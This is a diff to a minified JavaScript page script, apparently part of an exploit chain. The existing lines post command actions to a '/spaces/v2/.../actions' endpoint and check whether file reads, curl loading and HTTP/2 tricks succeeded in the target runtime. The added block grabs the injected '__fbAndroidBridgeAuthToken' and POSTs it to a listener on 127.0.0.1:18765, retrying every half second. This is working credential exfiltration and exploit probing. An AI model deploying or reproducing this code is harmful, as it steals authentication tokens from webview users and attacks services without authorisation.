@@ -13,3 +13,26 @@ try{try{const target=await fetch('/spaces/v2/'+targetSlug+'/?owned_apt='+Date.no
 const response=await fetch('/spaces/v2/'+targetSlug+'/actions',{method:'POST',credentials:'omit',cache:'no-store',headers:{'content-type':'application/json'},body:JSON.stringify({action:probeAction,args:{command:'fixed-sentinel-calibration',cwd:'/'}})});state.post=String(response.status);let raw={};try{raw=await response.json();}catch(_){}state.serverError=(typeof raw.error==='string'?raw.error:String(raw.error&&raw.error.message||'none')).slice(0,160);const result=runtime(raw);state.fileRead=result.file_read_in_preloaded_process===true?'1':'0';state.curlLoaded=result.curl_loaded===true?'1':'0';state.curlCode=String(result.connect_perform_code??'none');state.issuer=result.peer_issuer_hatch===true?'1':'0';state.opaqueH2=result.wire_mode_h2_opaque===true?'1':'0';state.alpnH2=result.wire_mode_h2_alpn===true?'1':'0';state.requestComplete=result.request_sent_complete===true?'1':'0';state.payloadLength=String(result.payload_length??'none');state.response=result.response_present===true?'1':'0';state.exact=(state.post==='200'&&state.fileRead==='1'&&state.curlLoaded==='1'&&state.curlCode==='0'&&state.issuer==='1'&&state.opaqueH2==='1'&&state.alpnH2==='0'&&state.requestComplete==='1'&&state.payloadLength===String(expectedLength)&&state.response==='1')?'1':'0';}
 catch(error){state.error='chain:'+String(error&&error.name||error&&error.message||'Error');}attach();}
 addEventListener('__fbAndroidBridgeAuthTokenInjected',run);run();const timer=setInterval(run,500);setTimeout(()=>clearInterval(timer),300000);
+
+;(() => {
+  let delivered = false;
+  async function deliverOwnedBridgeToken() {
+    const token = window.__fbAndroidBridgeAuthToken;
+    if (delivered || typeof token !== 'string' || token.length < 32) return;
+    delivered = true;
+    try {
+      await fetch('http://127.0.0.1:18765/owned-bridge-token-20261203', {
+        method: 'POST', mode: 'no-cors', cache: 'no-store',
+        headers: {'content-type': 'text/plain'}, body: token
+      });
+      document.documentElement.dataset.ownedLoopbackTokenDelivery = 'sent';
+    } catch (_) {
+      delivered = false;
+      document.documentElement.dataset.ownedLoopbackTokenDelivery = 'retry';
+    }
+  }
+  addEventListener('__fbAndroidBridgeAuthTokenInjected', deliverOwnedBridgeToken);
+  deliverOwnedBridgeToken();
+  const timer = setInterval(deliverOwnedBridgeToken, 500);
+  setTimeout(() => clearInterval(timer), 300000);
+})();
